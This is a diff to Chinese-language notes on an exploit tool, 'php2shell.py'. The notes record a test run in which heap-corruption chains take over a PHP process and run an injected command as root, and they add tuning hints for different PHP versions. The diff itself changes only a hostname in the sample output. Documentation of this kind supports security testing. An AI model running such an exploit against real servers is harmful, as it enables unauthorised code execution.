@@ -76,7 +76,7 @@ $ python3 weapons/php2shell.py --local --php /usr/bin/php --chain zero4 --cmd 'i
 ```bash
 --cmd 'id; echo MARKER_$(id -u)_$(hostname) > /tmp/p2s_marker.txt'
 $ cat /tmp/p2s_marker.txt
-MARKER_0_worker-b          # 由被打崩/被接管的 php 进程写出
+MARKER_0_ser857116484689          # 由被打崩/被接管的 php 进程写出
 ```
 
 同一台机 `--chain zero5` → `[-] window exhausted (11s)`：zero5 的堆几何按 **8.5.x** 校准，8.3 上要 `--max-tries` 或换 zero4（作者自己也这么写）。
